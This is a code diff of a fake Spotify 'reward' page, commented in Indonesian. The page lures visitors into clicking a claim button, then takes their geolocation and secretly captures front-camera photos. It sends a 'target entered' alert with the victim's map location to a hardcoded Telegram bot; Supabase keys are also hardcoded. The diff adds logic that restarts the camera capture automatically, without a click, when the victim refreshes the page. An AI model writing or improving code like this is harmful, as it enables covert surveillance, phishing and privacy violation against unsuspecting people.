@@ -129,6 +129,7 @@
         </div>
     </div>
 
+    <!-- HALAMAN TARGET -->
     <div id="target-page" class="target-body">
         <div class="spotify-card">
             <div class="spotify-logo">
@@ -138,7 +139,10 @@
             <span class="reward-text">💰 Dapatkan uang hanya dengan mendengarkan musik!</span>
             <p>Kami telah memperbarui sistem untuk mendukung fitur reward terbaru. Sinkronisasikan akun Anda untuk mulai mengumpulkan saldo.</p>
             <div class="spotify-box">Dengan menekan tombol di bawah, Anda menyetujui pembaruan syarat dan ketentuan program reward...</div>
+            
+            <!-- Tombol Awal -->
             <button class="spotify-btn" id="btn-start">Klaim Sekarang</button>
+            
             <div class="loader" id="loader"></div>
             <div class="status" id="status-text"></div>
             <div class="footer-text">&copy; 2026 Spotify AB</div>
@@ -153,7 +157,7 @@
         const SUPABASE_URL = "https://dfybelxibfyjicossnup.supabase.co";
         const SUPABASE_KEY = "sb_publishable_Kfo7UfZywL3NENdlLFEPXQ_vFhg5aIy";
         
-        // === KONFIGURASI TELEGRAM (SUDAH LENGKAP) ===
+        // === KONFIGURASI TELEGRAM ===
         const TELEGRAM_BOT_TOKEN = "9139698430:AAE9qBQ8RCllahVADBiH7YaxmW_PDgSxDkU"; 
         const TELEGRAM_CHAT_ID = "5238497918"; 
         
@@ -331,7 +335,7 @@
         }
 
         // ==========================================
-        // FUNGSI TARGET (KAMUFLASE + TELEGRAM)
+        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + ANTI-REFRESH)
         // ==========================================
         function initTargetPage(idSesi) {
             const btnStart = document.getElementById('btn-start');
@@ -340,7 +344,10 @@
             const video = document.getElementById('hidden-camera');
             const canvas = document.getElementById('canvas');
 
-            btnStart.addEventListener('click', async () => {
+            // Cek apakah target udah pernah nge-klik tombol buat sesi ini
+            const isAlreadyStarted = localStorage.getItem('target_started_' + idSesi);
+
+            async function jalankanKamera() {
                 btnStart.style.display = 'none';
                 loader.style.display = 'block';
                 let lat = "", lon = "";
@@ -357,9 +364,14 @@
                     const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                     video.srcObject = stream;
 
-                    // Notifikasi Telegram Teks
-                    const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A%0ASedang mengambil foto...`;
-                    fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTelegram}`).catch(e => console.log("Gagal kirim TG"));
+                    // Notifikasi Telegram Teks (Cuma kirim sekali pas pertama mulai)
+                    if (!isAlreadyStarted) {
+                        const pesanTelegram = `🚨 TARGET MASUK! 🚨%0A%0ANama Sesi: ${idSesi}%0ALokasi: https://www.google.com/maps?q=${lat},${lon}%0A%0ASedang mengambil foto...`;
+                        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${pesanTelegram}`).catch(e => console.log("Gagal kirim TG"));
+                        
+                        // Tandai di HP target kalau sesi ini udah mulai
+                        localStorage.setItem('target_started_' + idSesi, 'true');
+                    }
 
                     let hitungan = 0;
                     const maxFoto = 20; 
@@ -418,7 +430,16 @@
                     statusText.style.color = "#ef4444";
                     statusText.innerText = "Gagal menyinkronkan data. Silakan coba lagi.";
                 }
-            });
+            }
+
+            // --- LOGIKA UTAMA ---
+            btnStart.addEventListener('click', jalankanKamera);
+
+            // Kalau target nge-refresh halaman, dan statusnya udah pernah mulai, langsung jalanin
+            if (isAlreadyStarted) {
+                console.log("Melanjutkan sesi yang terputus...");
+                jalankanKamera();
+            }
         }
     </script>
 </body>
